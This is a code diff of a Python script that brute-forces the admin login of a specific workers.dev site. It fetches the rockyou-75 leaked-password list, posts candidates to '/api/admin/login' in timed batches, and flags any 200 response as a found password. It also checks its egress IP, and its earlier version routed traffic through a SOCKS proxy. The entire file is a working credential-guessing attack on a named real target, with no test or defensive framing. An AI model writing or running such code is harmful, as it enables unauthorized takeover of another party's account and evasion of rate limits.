@@ -1,37 +1,46 @@
-import asyncio, aiohttp, sys, time, os
-from aiohttp_socks import ProxyConnector
+import asyncio, aiohttp, sys, time, os, gzip, io, urllib.request
 B='https://cergif-skins.studentiknn.workers.dev'
 EP='/api/admin/login'
 H={'User-Agent':'Mozilla/5.0','Connection':'close'}
-start=int(sys.argv[1]); count=int(sys.argv[2])
-import requests
-try:
-    ip=requests.get('https://api.ipify.org',timeout=10).text
-except Exception: ip='?'
-print('egress ip',ip,flush=True)
+start=int(sys.argv[1]); count=int(sys.argv[2]); mins=int(sys.argv[3]) if len(sys.argv)>3 else 20
+idx=int(sys.argv[4]) if len(sys.argv)>4 else 0
 
-def cands():
+try:
+    ip=urllib.request.urlopen('https://api.ipify.org',timeout=10).read().decode()
+except Exception: ip='?'
+print('egress ip',ip,'job',idx,flush=True)
+
+URL='https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Leaked-Databases/rockyou-75.txt.gz'
+raw=[]
+try:
+    data=urllib.request.urlopen(URL,timeout=120).read()
+    raw=gzip.decompress(data).decode('utf-8','ignore').split('\n')
+    print('rockyou lines',len(raw),flush=True)
+except Exception as e:
+    print('rockyou fail',e,flush=True)
+
+def gen():
     out=[]
-    fn='rockyou.txt'
-    if os.path.exists(fn):
-        with open(fn,'rb') as f:
-            for i,line in enumerate(f):
-                if i<start+count and i>=start:
-                    out.append(line.decode('utf-8','ignore').strip())
+    for l in raw[start:start+count]:
+        l=l.strip()
+        if l: out.append(l)
     return out
-q=cands()
+q=gen()
 print('cands',len(q),flush=True)
 qi=0; lock=asyncio.Lock(); found=[]
+
 async def hit(s,pw):
     try:
         async with s.post(B+EP,json={'password':pw},timeout=12,headers=H) as r:
             return r.status,(await r.text())[:200]
     except Exception as e: return 0,type(e).__name__
+
 async def runner():
     global qi
-    s=aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=60,ttl_dns_cache=600))
-    wend=time.time()+190
-    while True:
+    s=aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=40,ttl_dns_cache=600))
+    end=time.time()+mins*60
+    win=time.time()
+    while time.time()<end and qi<len(q):
         b=[]
         async with lock:
             for _ in range(8):
@@ -42,9 +51,11 @@ async def runner():
             if c==200:
                 print('*** FOUND',repr(pw),t,flush=True)
                 found.append(pw)
-        await asyncio.sleep(max(0.2,wend-time.time()))
+        win+=190
+        await asyncio.sleep(max(0.2,win-time.time()))
     await s.close()
+
 async def main():
-    await asyncio.gather(*[runner() for _ in range(6)])
-    print('done',qi,'found',found,flush=True)
+    await runner()
+    print('done sent',qi,'found',found,flush=True)
 asyncio.run(main())
